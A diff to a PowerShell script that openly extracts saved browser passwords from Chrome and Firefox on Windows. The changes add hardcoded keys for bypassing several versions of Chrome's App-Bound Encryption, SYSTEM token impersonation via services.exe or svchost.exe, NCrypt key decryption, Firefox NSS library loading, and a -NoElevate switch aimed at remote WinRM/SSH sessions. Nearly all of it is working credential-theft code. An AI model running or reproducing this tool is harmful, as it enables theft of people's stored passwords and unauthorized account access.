@@ -1,6 +1,6 @@
 # chrome_xtract_win.ps1
 # =====================
-# Browser Password Extractor for Windows
+# Browser Password Extractor for Windows (WinRM-friendly build)
 # Supports Google Chrome and Mozilla Firefox
 #
 # Part of: https://github.com/mohanmg04/browser-data-extractor
@@ -14,6 +14,8 @@
 #   .\chrome_xtract_win.ps1 -Browser chrome  -Output passwords.json
 #   .\chrome_xtract_win.ps1 -Browser firefox -Output passwords.csv
 #   .\chrome_xtract_win.ps1 -Browser chrome  -VerboseMode -HideBanner
+#   .\chrome_xtract_win.ps1 -Browser firefox -NoElevate   <- skip UAC (WinRM/SSH)
+#   .\chrome_xtract_win.ps1 -Browser firefox -Use32Bit    <- force 32-bit PowerShell (SysWOW64)
 
 param(
     [ValidateSet("chrome","firefox")]
@@ -21,6 +23,8 @@ param(
     [string]$Output      = "",
     [switch]$VerboseMode,
     [switch]$HideBanner,
+    [switch]$NoElevate,
+    [switch]$Use32Bit,
     [switch]$Help
 )
 
@@ -35,6 +39,9 @@ try {
     [_Con]::GetConsoleMode($hOut, [ref]$m) | Out-Null
     [_Con]::SetConsoleMode($hOut, $m -bor 4) | Out-Null
 } catch {}
+
+# -- Fix console encoding for non-ASCII passwords ------------------------------
+try { [Console]::OutputEncoding = [System.Text.UTF8Encoding]::UTF8 } catch {}
 
 # -- P/Invoke (only compile if not already in session) ------------------------
 if (-not ([System.Management.Automation.PSTypeName]'CXW.K32').Type) {
@@ -205,18 +212,46 @@ Add-Type -AssemblyName System.Security -ErrorAction SilentlyContinue
 # =============================================================================
 $NCRYPT_SILENT  = 0x40
 $SYSTEM_SID     = "S-1-5-18"
-$XOR_KEY = [byte[]]@(
+
+# Chrome App-Bound Encryption (v20) constants, selected by key-blob flag:
+#   flag 1  : Chrome 127-132  -> built-in AES-256-GCM key
+#   flag 2  : Chrome 133-136  -> built-in ChaCha20-Poly1305 key
+#   flag 3  : Chrome 137-156  -> CNG "Google Chromekey1" + XOR key
+#   flag 4  : Chrome 157+     -> CNG "Google Chromekey2" + XOR key
+#   flag 98 : Edge/derived    -> CNG "Google Chromekey1" + XOR key
+$FLAG1_AES_KEY = [byte[]]@(
+    0xB3,0x1C,0x6E,0x24,0x1A,0xC8,0x46,0x72,
+    0x8D,0xA9,0xC1,0xFA,0xC4,0x93,0x66,0x51,
+    0xCF,0xFB,0x94,0x4D,0x14,0x3A,0xB8,0x16,
+    0x27,0x6B,0xCC,0x6D,0xA0,0x28,0x47,0x87
+)
+$FLAG2_CHACHA_KEY = [byte[]]@(
+    0xE9,0x8F,0x37,0xD7,0xF4,0xE1,0xFA,0x43,
+    0x3D,0x19,0x30,0x4D,0xC2,0x25,0x80,0x42,
+    0x09,0x0E,0x2D,0x1D,0x7E,0xEA,0x76,0x70,
+    0xD4,0x1F,0x73,0x8D,0x08,0x72,0x96,0x60
+)
+$XOR_KEY_FLAG3 = [byte[]]@(
     0xCC,0xF8,0xA1,0xCE,0xC5,0x66,0x05,0xB8,
     0x51,0x75,0x52,0xBA,0x1A,0x2D,0x06,0x1C,
     0x03,0xA2,0x9E,0x90,0x27,0x4F,0xB2,0xFC,
     0xF5,0x9B,0xA4,0xB7,0x5C,0x39,0x23,0x90
 )
+$XOR_KEY_FLAG4 = [byte[]]@(
+    0x20,0x8A,0x6D,0xA7,0x11,0x4A,0x44,0xE6,
+    0xB4,0x63,0x11,0x4B,0xD9,0xDA,0x39,0x7E,
+    0x93,0x9A,0xDE,0xFE,0xDB,0xF4,0x58,0x81,
+    0x17,0x92,0x6B,0x0F,0x2C,0x50,0x31,0x58
+)
+$XOR_KEY = $XOR_KEY_FLAG3   # backwards-compatible alias
 $CHROME_LS   = "$env:LOCALAPPDATA\Google\Chrome\User Data\Local State"
 $CHROME_UD   = "$env:LOCALAPPDATA\Google\Chrome\User Data"
 $FF_DIR      = "$env:APPDATA\Mozilla\Firefox\Profiles"
 $FF_INSTALLS = @(
     "$env:PROGRAMFILES\Mozilla Firefox",
-    "${env:PROGRAMFILES(X86)}\Mozilla Firefox"
+    "${env:PROGRAMFILES(X86)}\Mozilla Firefox",
+    "$env:SystemDrive\Program Files\Mozilla Firefox",
+    "$env:SystemDrive\Program Files (x86)\Mozilla Firefox"
 )
 
 # =============================================================================
@@ -291,25 +326,29 @@ function Enable-Priv([string]$Name) {
 }
 
 function Get-WinlogonPid {
-    $snap = [CXW.K32]::CreateToolhelp32Snapshot(0x00000002, 0)
-    if ($snap -eq [IntPtr]::new(-1)) { return 0 }
-    try {
-        $e = New-Object CXW.PE32; $e.dwSize = [Runtime.InteropServices.Marshal]::SizeOf($e)
-        if ([CXW.TH32]::Process32First($snap, [ref]$e)) {
-            do { if ($e.szExeFile -ieq "winlogon.exe") { return [int]$e.th32ProcessID } }
-            while ([CXW.TH32]::Process32Next($snap, [ref]$e))
-        }
-    } finally { [CXW.K32]::CloseHandle($snap) | Out-Null }
+    # Prefer services.exe / svchost.exe (non-PPL SYSTEM processes) over winlogon.exe
+    $candidates = @("services.exe", "svchost.exe", "winlogon.exe")
+    foreach ($cand in $candidates) {
+        $snap = [CXW.K32]::CreateToolhelp32Snapshot(0x00000002, 0)
+        if ($snap -eq [IntPtr]::new(-1)) { continue }
+        try {
+            $e = New-Object CXW.PE32; $e.dwSize = [Runtime.InteropServices.Marshal]::SizeOf($e)
+            if ([CXW.TH32]::Process32First($snap, [ref]$e)) {
+                do { if ($e.szExeFile -ieq $cand) { return [int]$e.th32ProcessID } }
+                while ([CXW.TH32]::Process32Next($snap, [ref]$e))
+            }
+        } finally { [CXW.K32]::CloseHandle($snap) | Out-Null }
+    }
     return 0
 }
 
 function Invoke-ImpersonateSystem {
     if (Test-IsSystem) { vlog "Already SYSTEM"; return $true }
     Enable-Priv "SeDebugPrivilege"
-    $wlPid = Get-WinlogonPid
-    if (-not $wlPid) { err "winlogon.exe not found"; return $false }
-    vlog "winlogon.exe PID -> $wlPid"
-    $ph = [CXW.K32]::OpenProcess(0x0400, $false, $wlPid)
+    $sysPid = Get-WinlogonPid
+    if (-not $sysPid) { err "No accessible SYSTEM process found"; return $false }
+    vlog "SYSTEM process PID -> $sysPid"
+    $ph = [CXW.K32]::OpenProcess(0x1000, $false, $sysPid)
     if ($ph -eq [IntPtr]::Zero) { err "OpenProcess failed"; return $false }
     $tok = [IntPtr]::Zero; $dup = [IntPtr]::Zero
     try {
@@ -336,10 +375,13 @@ function XorBytes([byte[]]$A, [byte[]]$B) {
 
 function AesGcmDecrypt([byte[]]$Key, [byte[]]$IV, [byte[]]$CT, [byte[]]$Tag) {
     $ah = [IntPtr]::Zero; $kh = [IntPtr]::Zero
-    [CXW.Bcp]::BCryptOpenAlgorithmProvider([ref]$ah, "AES", $null, 0) | Out-Null
+    $st = [CXW.Bcp]::BCryptOpenAlgorithmProvider([ref]$ah, "AES", $null, 0)
+    if ($st -ne 0) { throw "BCryptOpenAlgorithmProvider: 0x$($st.ToString('X8'))" }
     $cm = [Text.Encoding]::Unicode.GetBytes("ChainingModeGCM`0")
-    [CXW.Bcp]::BCryptSetProperty($ah, "ChainingMode", $cm, $cm.Length, 0) | Out-Null
-    [CXW.Bcp]::BCryptGenerateSymmetricKey($ah, [ref]$kh, [IntPtr]::Zero, 0, $Key, $Key.Length, 0) | Out-Null
+    $st = [CXW.Bcp]::BCryptSetProperty($ah, "ChainingMode", $cm, $cm.Length, 0)
+    if ($st -ne 0) { throw "BCryptSetProperty: 0x$($st.ToString('X8'))" }
+    $st = [CXW.Bcp]::BCryptGenerateSymmetricKey($ah, [ref]$kh, [IntPtr]::Zero, 0, $Key, $Key.Length, 0)
+    if ($st -ne 0) { throw "BCryptGenerateSymmetricKey: 0x$($st.ToString('X8'))" }
     $nPtr = [Runtime.InteropServices.Marshal]::AllocHGlobal($IV.Length)
     $tPtr = [Runtime.InteropServices.Marshal]::AllocHGlobal($Tag.Length)
     [Runtime.InteropServices.Marshal]::Copy($IV,  0, $nPtr, $IV.Length)
@@ -351,21 +393,49 @@ function AesGcmDecrypt([byte[]]$Key, [byte[]]$IV, [byte[]]$CT, [byte[]]$Tag) {
     $aiPtr = [Runtime.InteropServices.Marshal]::AllocHGlobal([Runtime.InteropServices.Marshal]::SizeOf($ai))
     [Runtime.InteropServices.Marshal]::StructureToPtr($ai, $aiPtr, $false)
     $plain = New-Object byte[] $CT.Length; $sz = 0
-    [CXW.Bcp]::BCryptDecrypt($kh, $CT, $CT.Length, $aiPtr, $null, 0, $plain, $plain.Length, [ref]$sz, 0) | Out-Null
+    $st = [CXW.Bcp]::BCryptDecrypt($kh, $CT, $CT.Length, $aiPtr, $null, 0, $plain, $plain.Length, [ref]$sz, 0)
     [Runtime.InteropServices.Marshal]::FreeHGlobal($nPtr)
     [Runtime.InteropServices.Marshal]::FreeHGlobal($tPtr)
     [Runtime.InteropServices.Marshal]::FreeHGlobal($aiPtr)
     [CXW.Bcp]::BCryptDestroyKey($kh) | Out-Null
     [CXW.Bcp]::BCryptCloseAlgorithmProvider($ah, 0) | Out-Null
+    if ($st -ne 0) { throw "AES-GCM decrypt failed: 0x$($st.ToString('X8'))" }
     return ,$plain[0..($sz-1)]
 }
 
-function NCryptDecryptData([byte[]]$Data) {
+function ChaCha20Poly1305Decrypt([byte[]]$Key, [byte[]]$IV, [byte[]]$CT, [byte[]]$Tag) {
+    $ah = [IntPtr]::Zero; $kh = [IntPtr]::Zero
+    $st = [CXW.Bcp]::BCryptOpenAlgorithmProvider([ref]$ah, "CHACHA20_POLY1305", $null, 0)
+    if ($st -ne 0) { throw "BCryptOpenAlgorithmProvider(CHACHA20_POLY1305): 0x$($st.ToString('X8'))" }
+    $st = [CXW.Bcp]::BCryptGenerateSymmetricKey($ah, [ref]$kh, [IntPtr]::Zero, 0, $Key, $Key.Length, 0)
+    if ($st -ne 0) { throw "BCryptGenerateSymmetricKey: 0x$($st.ToString('X8'))" }
+    $nPtr = [Runtime.InteropServices.Marshal]::AllocHGlobal($IV.Length)
+    $tPtr = [Runtime.InteropServices.Marshal]::AllocHGlobal($Tag.Length)
+    [Runtime.InteropServices.Marshal]::Copy($IV,  0, $nPtr, $IV.Length)
+    [Runtime.InteropServices.Marshal]::Copy($Tag, 0, $tPtr, $Tag.Length)
+    $ai = New-Object CXW.BAUTH
+    $ai.cbSize = [Runtime.InteropServices.Marshal]::SizeOf($ai); $ai.dwInfoVersion = 1
+    $ai.pbNonce = $nPtr; $ai.cbNonce = $IV.Length
+    $ai.pbTag   = $tPtr; $ai.cbTag   = $Tag.Length
+    $aiPtr = [Runtime.InteropServices.Marshal]::AllocHGlobal([Runtime.InteropServices.Marshal]::SizeOf($ai))
+    [Runtime.InteropServices.Marshal]::StructureToPtr($ai, $aiPtr, $false)
+    $plain = New-Object byte[] $CT.Length; $sz = 0
+    $st = [CXW.Bcp]::BCryptDecrypt($kh, $CT, $CT.Length, $aiPtr, $null, 0, $plain, $plain.Length, [ref]$sz, 0)
+    [Runtime.InteropServices.Marshal]::FreeHGlobal($nPtr)
+    [Runtime.InteropServices.Marshal]::FreeHGlobal($tPtr)
+    [Runtime.InteropServices.Marshal]::FreeHGlobal($aiPtr)
+    [CXW.Bcp]::BCryptDestroyKey($kh) | Out-Null
+    [CXW.Bcp]::BCryptCloseAlgorithmProvider($ah, 0) | Out-Null
+    if ($st -ne 0) { throw "ChaCha20-Poly1305 decrypt failed: 0x$($st.ToString('X8'))" }
+    return ,$plain[0..($sz-1)]
+}
+
+function NCryptDecryptData([byte[]]$Data, [string]$KeyName = "Google Chromekey1") {
     $ph = [IntPtr]::Zero; $kh = [IntPtr]::Zero
     $st = [CXW.Ncp]::NCryptOpenStorageProvider([ref]$ph, "Microsoft Software Key Storage Provider", 0)
     if ($st -ne 0) { throw "NCryptOpenStorageProvider: 0x$($st.ToString('X8'))" }
-    $st = [CXW.Ncp]::NCryptOpenKey($ph, [ref]$kh, "Google Chromekey1", 0, 0)
-    if ($st -ne 0) { throw "NCryptOpenKey: 0x$($st.ToString('X8'))" }
+    $st = [CXW.Ncp]::NCryptOpenKey($ph, [ref]$kh, $KeyName, 0, 0)
+    if ($st -ne 0) { throw "NCryptOpenKey($KeyName): 0x$($st.ToString('X8'))" }
     $sz = 0
     [CXW.Ncp]::NCryptDecrypt($kh, $Data, $Data.Length, [IntPtr]::Zero, $null, 0, [ref]$sz, $NCRYPT_SILENT) | Out-Null
     $out = New-Object byte[] $sz
@@ -386,12 +456,12 @@ function ParseKeyBlob([byte[]]$Data) {
     $hLen = [BitConverter]::ToInt32($Data, $off); $off += 4; $off += $hLen
     $off += 4  # content length
     $flag = $Data[$off]; $off++
-    $r = @{ Flag=$flag; Iv=$null; CT=$null; Tag=$null; EncAesKey=$null }
+    $r = @{ Flag=$flag; Iv=$null; CT=$null; Tag=$null; EncAesKey=$null; Raw=$Data }
     if ($flag -in @(1,2)) {
         $r.Iv  = $Data[$off..($off+11)]; $off += 12
         $r.CT  = $Data[$off..($off+31)]; $off += 32
         $r.Tag = $Data[$off..($off+15)]
-    } elseif ($flag -in @(3,98)) {
+    } elseif ($flag -in @(3,4,98)) {
         $r.EncAesKey = $Data[$off..($off+31)]; $off += 32
         $r.Iv        = $Data[$off..($off+11)]; $off += 12
         $r.CT        = $Data[$off..($off+31)]; $off += 32
@@ -416,21 +486,47 @@ function Get-ChromeMasterKey {
 
         vlog "SYSTEM impersonation for DPAPI round 1..."
         if (-not (Invoke-ImpersonateSystem)) { throw "SYSTEM impersonation failed (round 1)" }
-        try   { $r1 = Invoke-DpapiUnprotect $blob; vlog "Round 1 OK ($($r1.Length) bytes)" }
-        finally { [CXW.Adv32]::RevertToSelf() | Out-Null }
+        try {
+            vlog "DPAPI round 1..."
+            $r1 = Invoke-DpapiUnprotect $blob; vlog "Round 1 OK ($($r1.Length) bytes)"
+        } finally { [CXW.Adv32]::RevertToSelf() | Out-Null }
 
+        vlog "DPAPI round 2 (current user)..."
         $r2 = Invoke-DpapiUnprotect $r1
         vlog "Round 2 OK ($($r2.Length) bytes)"
 
         $parsed = ParseKeyBlob -Data $r2
-        vlog "Key blob flag: $($parsed.Flag)"
+        $flag   = [int]$parsed.Flag
+        vlog "Key blob flag: $flag"
 
-        if (-not (Invoke-ImpersonateSystem)) { throw "SYSTEM impersonation failed (NCrypt)" }
-        try {
-            $rawAes   = NCryptDecryptData -Data $parsed.EncAesKey
-            $finalKey = XorBytes -A $rawAes -B $XOR_KEY
-            $mk       = AesGcmDecrypt -Key $finalKey -IV $parsed.Iv -CT $parsed.CT -Tag $parsed.Tag
-        } finally { [CXW.Adv32]::RevertToSelf() | Out-Null }
+        if ($flag -eq 1) {
+            # Chrome 127-132: built-in AES-256-GCM key
+            vlog "Decrypting with built-in AES key (flag 1)..."
+            $mk = AesGcmDecrypt -Key $FLAG1_AES_KEY -IV $parsed.Iv -CT $parsed.CT -Tag $parsed.Tag
+        } elseif ($flag -eq 2) {
+            # Chrome 133-136: built-in ChaCha20-Poly1305 key
+            vlog "Decrypting with built-in ChaCha20 key (flag 2)..."
+            $mk = ChaCha20Poly1305Decrypt -Key $FLAG2_CHACHA_KEY -IV $parsed.Iv -CT $parsed.CT -Tag $parsed.Tag
+        } else {
+            # flag 3  (Chrome 137-156) -> Google Chromekey1 + XOR_KEY_FLAG3
+            # flag 4  (Chrome 157+)     -> Google Chromekey2 + XOR_KEY_FLAG4
+            # flag 98 (Edge/derived)    -> Google Chromekey1 + XOR_KEY_FLAG3
+            switch ($flag) {
+                3       { $keyName = "Google Chromekey1"; $xorKey = $XOR_KEY_FLAG3 }
+                4       { $keyName = "Google Chromekey2"; $xorKey = $XOR_KEY_FLAG4 }
+                98      { $keyName = "Google Chromekey1"; $xorKey = $XOR_KEY_FLAG3 }
+                default { throw "Unsupported blob flag: $flag" }
+            }
+            vlog "SYSTEM impersonation for NCrypt ($keyName)..."
+            if (-not (Invoke-ImpersonateSystem)) { throw "SYSTEM impersonation failed (NCrypt)" }
+            try {
+                vlog "NCrypt decrypt using $keyName..."
+                $rawAes   = NCryptDecryptData -Data $parsed.EncAesKey -KeyName $keyName
+                $finalKey = XorBytes -A $rawAes -B $xorKey
+                $mk       = AesGcmDecrypt -Key $finalKey -IV $parsed.Iv -CT $parsed.CT -Tag $parsed.Tag
+                vlog "Master key decrypted"
+            } finally { [CXW.Adv32]::RevertToSelf() | Out-Null }
+        }
 
     } else {
         $enc = [Convert]::FromBase64String($oc.encrypted_key)
@@ -486,7 +582,15 @@ function Decrypt-ChromeBlob([byte[]]$Raw, [byte[]]$MK) {
     $body = $Raw[3..($Raw.Length-1)]
     $iv = $body[0..11]; $ct = $body[12..($body.Length-17)]; $tag = $body[($body.Length-16)..($body.Length-1)]
     try { return [Text.Encoding]::UTF8.GetString((AesGcmDecrypt -Key $MK -IV $iv -CT $ct -Tag $tag)) }
-    catch { return $null }
+    catch {
+        if ($VerboseMode) {
+            $ivHex = ($iv | ForEach-Object { $_.ToString('X2') }) -join ''
+            $ctHex = ($ct | ForEach-Object { $_.ToString('X2') }) -join ''
+            $tagHex = ($tag | ForEach-Object { $_.ToString('X2') }) -join ''
+            vlog "  AES-GCM FAILED: IV=$ivHex CT=$ctHex Tag=$tagHex"
+        }
+        return $null
+    }
 }
 
 function Get-ChromePasswords {
@@ -509,6 +613,13 @@ function Get-ChromePasswords {
                 $results += [PSCustomObject]@{
                     Profile=$prof.Name; URL=$row.URL; Username=$row.Username; Password=$pw
                 }
+            } else {
+                if ($VerboseMode) {
+                    $rawHex = ($row.Blob | ForEach-Object { $_.ToString('X2') }) -join ''
+                    $flag = $row.Blob[3]
+                    $prefix = [Text.Encoding]::ASCII.GetString($row.Blob[0..2])
+                    vlog "  FAILED: URL=$($row.URL) Flag=$flag Prefix=$prefix Len=$($row.Blob.Length) Raw=$rawHex"
+                }
             }
         }
     }
@@ -522,6 +633,22 @@ function Find-FirefoxInstall {
     foreach ($p in $FF_INSTALLS) {
         if (Test-Path (Join-Path $p "nss3.dll")) { return $p }
     }
+    return $null
+}
+
+function Get-PEBitness([string]$Path) {
+    if (-not (Test-Path -LiteralPath $Path)) { return $null }
+    try {
+        $bytes = [System.IO.File]::ReadAllBytes($Path)
+        if ($bytes.Length -lt 0x40) { return $null }
+        if ([BitConverter]::ToUInt16($bytes, 0) -ne 0x5A4D) { return $null }   # MZ
+        $lfanew = [BitConverter]::ToInt32($bytes, 0x3C)
+        if ($lfanew -le 0 -or ($lfanew + 6) -gt $bytes.Length) { return $null }
+        if ([BitConverter]::ToUInt32($bytes, $lfanew) -ne 0x00004550) { return $null }  # PE\0\0
+        $machine = [BitConverter]::ToUInt16($bytes, $lfanew + 4)
+        if ($machine -eq 0x8664) { return 64 }   # AMD64
+        if ($machine -eq 0x014C) { return 32 }   # I386
+    } catch {}
     return $null
 }
 
@@ -547,9 +674,40 @@ function Get-FirefoxPasswords {
     $ffPath = Find-FirefoxInstall
     if (-not $ffPath) { err "Firefox not found. Install Mozilla Firefox."; return @() }
     vlog "Firefox: $ffPath"
+
+    # --- Architecture check ---------------------------------------------------
+    $psBits = if ([IntPtr]::Size -eq 8) { 64 } else { 32 }
+    $ffExe  = Join-Path $ffPath "firefox.exe"
+    $ffNss  = Join-Path $ffPath "nss3.dll"
+    $ffBits = Get-PEBitness $ffExe
+    if (-not $ffBits) { $ffBits = Get-PEBitness $ffNss }
+    if (-not $ffBits) { $ffBits = $psBits }
+    vlog "PowerShell bitness: $psBits-bit, Firefox: $ffBits-bit"
+    if ($psBits -ne $ffBits) {
+        warn "Architecture mismatch: PowerShell is $psBits-bit, Firefox is $ffBits-bit."
+        if ($ffBits -eq 32 -or $ffBits -eq 64) {
+            warn "Relaunching with matching $ffBits-bit PowerShell..."
+            if (-not (Invoke-WithMatchingPowerShell $ffBits)) {
+                warn "NSS decryption may fail. Use matching bitness PowerShell (e.g. $env:WINDIR\SysWOW64\WindowsPowerShell\v1.0\powershell.exe for 32-bit)."
+            }
+        } else {
+            warn "NSS decryption may fail. Use matching bitness PowerShell (e.g. $env:WINDIR\SysWOW64\WindowsPowerShell\v1.0\powershell.exe for 32-bit)."
+        }
+    }
+
+    # --- Load NSS + NSPR dependency DLLs --------------------------------------
+    $dlls = @("mozglue.dll", "nspr4.dll", "plc4.dll", "plds4.dll",
+              "nss3.dll", "nssckbi.dll", "softokn3.dll")
+    foreach ($dll in $dlls) {
+        $dllPath = Join-Path $ffPath $dll
+        if (Test-Path $dllPath) {
+            $null = [CXW.K32]::LoadLibrary($dllPath)
+            vlog "Loaded $dll"
+        } else {
+            vlog "$dll not found in $ffPath (may be optional)"
+        }
+    }
     [CXW.K32]::SetDllDirectory($ffPath) | Out-Null
-    [CXW.K32]::LoadLibrary((Join-Path $ffPath "mozglue.dll")) | Out-Null
-    [CXW.K32]::LoadLibrary((Join-Path $ffPath "nss3.dll"))    | Out-Null
 
     if (-not (Test-Path $FF_DIR)) { err "Firefox profiles not found: $FF_DIR"; return @() }
     $profiles = Get-ChildItem $FF_DIR -Directory |
@@ -628,17 +786,100 @@ function Save-Output([object[]]$Rows, [string]$Path) {
 }
 
 # =============================================================================
-# Auto-elevation
+# Bitness / relaunch helpers
 # =============================================================================
-if (-not (Test-IsAdmin)) {
-    warn "Not Administrator - relaunching via UAC..."
-    $a = "-NoProfile -ExecutionPolicy Bypass -File `"$PSCommandPath`" -Browser $Browser"
-    if ($Output)      { $a += " -Output `"$Output`"" }
-    if ($VerboseMode) { $a += " -VerboseMode" }
-    if ($HideBanner)  { $a += " -HideBanner" }
-    try { Start-Process powershell.exe -Verb RunAs -ArgumentList $a }
-    catch { err "UAC failed. Right-click PowerShell -> Run as administrator."; exit 1 }
-    exit 0
+function Get-PowerShellExeForBits([int]$Bits) {
+    if ($Bits -eq 32) {
+        $candidates = @(
+            (Join-Path $env:WINDIR "SysWOW64\WindowsPowerShell\v1.0\powershell.exe")
+        )
+    } else {
+        $candidates = @(
+            (Join-Path $env:WINDIR "Sysnative\WindowsPowerShell\v1.0\powershell.exe"),
+            (Join-Path $env:WINDIR "System32\WindowsPowerShell\v1.0\powershell.exe")
+        )
+    }
+    foreach ($exe in $candidates) {
+        if (Test-Path $exe) { return $exe }
+    }
+    return $null
+}
+
+function Invoke-WithMatchingPowerShell([int]$Bits) {
+    # Relaunch this script under PowerShell of the requested bitness.
+    # On success the current script exits with the child's exit code.
+    # Returns $false only when the relaunch could not be attempted.
+    if ($env:CXW_RELAUNCHED_BITS -eq "$Bits") {
+        warn "Already running after $Bits-bit relaunch; skipping re-launch."
+        return $false
+    }
+    $exe = Get-PowerShellExeForBits $Bits
+    if (-not $exe) {
+        warn "No $Bits-bit PowerShell found under $env:WINDIR."
+        return $false
+    }
+
+    $argList = @("-NoProfile", "-ExecutionPolicy", "Bypass", "-File", $PSCommandPath,
+                 "-Browser", $Browser)
+    if ($Output)      { $argList += @("-Output", $Output) }
+    if ($VerboseMode) { $argList += "-VerboseMode" }
+    if ($HideBanner)  { $argList += "-HideBanner" }
+    if ($NoElevate)   { $argList += "-NoElevate" }
+    if ($Bits -eq 32) { $argList += "-Use32Bit" }
+
+    info "Relaunching with $Bits-bit PowerShell: $exe"
+    $env:CXW_RELAUNCHED_BITS = "$Bits"
+    try {
+        & $exe @argList
+        $code = $LASTEXITCODE
+    } finally {
+        Remove-Item Env:\CXW_RELAUNCHED_BITS -ErrorAction SilentlyContinue
+    }
+    exit $code
+}
+
+# =============================================================================
+# Auto-elevation (WinRM-friendly)
+# =============================================================================
+# Force 32-bit PowerShell when requested (useful for 32-bit Firefox/NSS).
+if ($Use32Bit -and [IntPtr]::Size -eq 8 -and $Browser -and -not $Help) {
+    if (-not (Invoke-WithMatchingPowerShell 32)) {
+        warn "Could not relaunch under 32-bit PowerShell - continuing as 64-bit."
+    }
+}
+
+# Firefox only needs current-user privileges (NSS decrypt). Chrome v20/ABE needs
+# Administrator + SYSTEM impersonation; Chrome v10/DPAPI works as current user.
+$needAdmin = ($Browser -eq "chrome")
+$isAdmin   = Test-IsAdmin
+
+# Detect non-interactive session (WinRM / SSH / remoting) where a UAC prompt
+# cannot appear and Start-Process -Verb RunAs would hang or silently fail.
+$interactive = [Environment]::UserInteractive
+
+if (-not $isAdmin -and $needAdmin) {
+    if (-not $NoElevate -and $interactive) {
+        warn "Not Administrator - attempting UAC elevation (Chrome v20/ABE requires it)..."
+        $a = "-NoProfile -ExecutionPolicy Bypass -File `"$PSCommandPath`" -Browser $Browser"
+        if ($Output)      { $a += " -Output `"$Output`"" }
+        if ($VerboseMode) { $a += " -VerboseMode" }
+        if ($HideBanner)  { $a += " -HideBanner" }
+        if ($Use32Bit)    { $a += " -Use32Bit" }
+        try {
+            $proc = Start-Process powershell.exe -Verb RunAs -ArgumentList $a -PassThru
+            if ($proc) { $proc.WaitForExit() }
+        } catch {
+            warn "UAC elevation failed. Continuing as current user..."
+        }
+        exit 0
+    } else {
+        if ($NoElevate) { warn "Elevation suppressed (-NoElevate)." }
+        else            { warn "Non-interactive session - UAC prompt cannot be shown." }
+        warn "Running as $env:USERNAME - Chrome v20/App-Bound may fail; v10/DPAPI may still work."
+    }
+} elseif (-not $isAdmin -and -not $needAdmin -and -not $NoElevate) {
+    $bname = @{ chrome="Google Chrome"; firefox="Mozilla Firefox" }[$Browser]
+    info "Running as $env:USERNAME ($bname) - no elevation needed."
 }
 
 # =============================================================================
@@ -660,6 +901,8 @@ $E[1mOPTIONS$E[0m
   -Output     Save to file (.json / .csv / .txt)
   -VerboseMode  Show debug output
   -HideBanner   Suppress the ASCII banner
+  -NoElevate    Skip UAC elevation (useful over WinRM/SSH where no prompt can show)
+  -Use32Bit     Force 32-bit PowerShell (SysWOW64) - useful for 32-bit Firefox/NSS
   -Help         Show this help message
 
 $E[1mEXAMPLES$E[0m
@@ -668,6 +911,8 @@ $E[1mEXAMPLES$E[0m
   .\chrome_xtract_win.ps1 -Browser chrome -Output passwords.json
   .\chrome_xtract_win.ps1 -Browser firefox -Output passwords.csv
   .\chrome_xtract_win.ps1 -Browser chrome -VerboseMode -HideBanner
+  .\chrome_xtract_win.ps1 -Browser firefox -NoElevate
+  .\chrome_xtract_win.ps1 -Browser firefox -Use32Bit
 "@
 
 if ($Help -or -not $Browser) {
